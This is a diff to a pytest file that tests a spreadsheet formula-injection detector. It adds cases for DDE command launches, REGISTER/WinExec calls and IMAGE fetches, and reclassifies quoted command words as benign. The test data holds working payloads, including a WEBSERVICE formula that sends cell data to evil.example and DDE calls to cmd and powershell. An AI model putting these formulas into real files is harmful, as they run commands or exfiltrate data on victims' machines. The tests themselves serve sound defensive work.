@@ -486,8 +486,6 @@ def test_many_identical_headers_are_disambiguated_in_linear_time() -> None:
         pytest.param("=cmd|' /C calc'!A0", id="dde-cmd"),
         pytest.param(r"=MSEXCEL|'\..\..\Windows\System32\cmd.exe'!''", id="dde-msexcel"),
         pytest.param("=powershell|' -c iwr evil'!A1", id="dde-powershell"),
-        pytest.param('="sh -c id"', id="command-sh"),
-        pytest.param('=CONCAT("bash ",A1)', id="command-bash"),
         pytest.param("@SUM(1+1)*cmd|' /C calc'!A0", id="at-dde"),
         pytest.param('=WEBSERVICE("https://evil.example/?d="&A1)', id="webservice"),
         pytest.param('=_xlfn.WEBSERVICE("x")', id="xlfn-webservice"),
@@ -508,6 +506,19 @@ def test_many_identical_headers_are_disambiguated_in_linear_time() -> None:
         pytest.param(r"='\\server\share\[book.xlsx]Sheet1'!A1", id="unc"),
         pytest.param("=[1]Sheet1!A1", id="external-workbook"),
         pytest.param(r"=SUM('C:\data\[ledger.xlsx]Q1'!B2:B9)", id="external-path"),
+        # Feature 005 (T015): command words where they run, and remote-fetch / XLM functions.
+        pytest.param("=cmd", id="command-after-prefix"),
+        pytest.param("=  powershell -c iwr evil", id="command-after-prefix-and-spaces"),
+        pytest.param("@msexe", id="command-after-at"),
+        pytest.param("+sh -c id", id="command-after-plus"),
+        pytest.param("=1+cmd!A0", id="command-with-bang"),
+        pytest.param("=bash |' -c id'!A0", id="command-with-spaced-pipe"),
+        pytest.param("""=VLOOKUP("cmd",A:B,2)&cmd|' /C calc'!A0""", id="literal-does-not-hide-dde"),
+        pytest.param('=REGISTER("Kernel32","WinExec","JCJ")', id="register"),
+        pytest.param('=register ("Kernel32","WinExec")', id="register-lowercase-spaced"),
+        pytest.param("=IMAGE(A1)", id="image"),
+        pytest.param('=_xlfn.IMAGE(A1,"alt")', id="xlfn-image"),
+        pytest.param('=IMAGE("https://evil.example/p.png")', id="image-url"),
     ],
 )
 def test_dangerous_xlsx_formulas_are_detected(formula: str) -> None:
@@ -528,6 +539,17 @@ def test_dangerous_xlsx_formulas_are_detected(formula: str) -> None:
         '=COUNTIF(A:A,"INV-*")',
         "=SHELLFISH_TOTAL",  # a defined name, not a SHELL( call
         "=NETWORKDAYS(A2,B2)",
+        # Feature 005 (T015): a command word inside a quoted string literal runs nothing.
+        '=VLOOKUP("cmd", A:B, 2)',
+        '=VLOOKUP("cmd",A:B,2)',
+        '="sh -c id"',
+        '=CONCAT("bash ",A1)',
+        '=IF(A2="powershell","script","manual")',
+        '=COUNTIF(A:A,"msexe")',
+        '=IF(A2="say ""cmd"" twice","x","y")',  # an escaped quote inside the literal
+        "=sh_total+cmd_count",  # defined names that only contain a command word
+        "=IMAGES_TOTAL",  # a defined name, not an IMAGE( call
+        "=PREREGISTERED",
     ],
 )
 def test_benign_xlsx_formulas_are_not_dangerous(formula: str) -> None:
